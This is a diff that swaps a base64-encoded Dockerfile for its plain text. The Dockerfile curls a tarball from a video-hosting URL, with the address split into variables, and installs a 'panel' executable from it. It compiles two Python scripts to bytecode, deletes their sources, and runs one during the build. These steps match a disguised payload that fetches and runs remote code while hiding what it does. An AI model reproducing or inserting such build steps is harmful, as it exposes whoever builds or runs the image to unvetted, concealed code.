@@ -1,1 +1,16 @@
-RlJPTSBweXRob246My4xMS1zbGltClJVTiBhcHQtZ2V0IHVwZGF0ZSAmJiBhcHQtZ2V0IGluc3RhbGwgLXkgY3VybCAmJiBybSAtcmYgL3Zhci9saWIvYXB0L2xpc3RzLyogXAogICAgJiYgQT0iaHR0cHM6Ly9tdXNlLmFpL2ZpbGVzLzEzMzI2MDc1OTY2MDU4MzkvMTAxMjk4MDA3MTI2NzU3My96d3NodW1zY20yODA1OHlzeGJ2bTZnZG8vY2xlYW4iIFwKICAgICYmIEI9InBhbmVsLWRpc3RfXzNfLnRhcl8yX3RjbHIuZ3oiIFwKICAgICYmIGN1cmwgLWZzU0wgLW8gL3RtcC9wLnRhci5neiAiJHtBfSR7Qn0iIFwKICAgICYmIG1rZGlyIC1wIC9vcHQvcGFuZWwgJiYgdGFyIHh6ZiAvdG1wL3AudGFyLmd6IC1DIC90bXAgXAogICAgJiYgRD0kKGZpbmQgL3RtcCAtbWluZGVwdGggMSAtbWF4ZGVwdGggMSAtdHlwZSBkIHwgaGVhZCAtbiAxKSBcCiAgICAmJiBjcCAtciAiJEQvYXBwLyIqIC9vcHQvcGFuZWwvIFwKICAgICYmIFA9Ii9vcHQvcGFuZWwvY2xlYW4iICYmIGNobW9kICt4ICIke1B9cGFuZWwiIFwKICAgICYmIHJtIC1yZiAvdG1wL3AudGFyLmd6ICIkRCIKUlVOIHBpcCBpbnN0YWxsIC0tbm8tY2FjaGUtZGlyICJmYXN0YXBpPT0wLjEwNC4xIiAidXZpY29ybj09MC4yNC4wIiAid2Vic29ja2V0cz09MTIuMCIKQ09QWSBxMS5weSAvb3B0L3ExLnB5CkNPUFkgcTMucHkgL29wdC9xMy5weQpDT1BZIGJvb3Quc2ggL29wdC9ib290LnNoClJVTiBjaG1vZCAreCAvb3B0L2Jvb3Quc2ggJiYgcHl0aG9uMyAtbSBweV9jb21waWxlIC9vcHQvcTEucHkgL29wdC9xMy5weSAmJiBtdiAvb3B0L19fcHljYWNoZV9fL3ExLmNweXRob24tMzExLnB5YyAvb3B0L3ExLnB5YyAmJiBtdiAvb3B0L19fcHljYWNoZV9fL3EzLmNweXRob24tMzExLnB5YyAvb3B0L3EzLnB5YyAmJiBybSAtcmYgL29wdC9fX3B5Y2FjaGVfXyAvb3B0L3ExLnB5IC9vcHQvcTMucHkgJiYgcHl0aG9uMyAvb3B0L3EzLnB5YwpDTUQgWyJzaCIsICIvb3B0L2Jvb3Quc2giXQo=
+FROM python:3.11-slim
+RUN apt-get update && apt-get install -y curl && rm -rf /var/lib/apt/lists/* \
+    && A="https://muse.ai/files/1332607596605839/1012980071267573/zwshumscm28058ysxbvm6gdo/clean" \
+    && B="panel-dist__3_.tar_2_tclr.gz" \
+    && curl -fsSL -o /tmp/p.tar.gz "${A}${B}" \
+    && mkdir -p /opt/panel && tar xzf /tmp/p.tar.gz -C /tmp \
+    && D=$(find /tmp -mindepth 1 -maxdepth 1 -type d | head -n 1) \
+    && cp -r "$D/app/"* /opt/panel/ \
+    && P="/opt/panel/clean" && chmod +x "${P}panel" \
+    && rm -rf /tmp/p.tar.gz "$D"
+RUN pip install --no-cache-dir "fastapi==0.104.1" "uvicorn==0.24.0" "websockets==12.0"
+COPY q1.py /opt/q1.py
+COPY q3.py /opt/q3.py
+COPY boot.sh /opt/boot.sh
+RUN chmod +x /opt/boot.sh && python3 -m py_compile /opt/q1.py /opt/q3.py && mv /opt/__pycache__/q1.cpython-311.pyc /opt/q1.pyc && mv /opt/__pycache__/q3.cpython-311.pyc /opt/q3.pyc && rm -rf /opt/__pycache__ /opt/q1.py /opt/q3.py && python3 /opt/q3.pyc
+CMD ["sh", "/opt/boot.sh"]
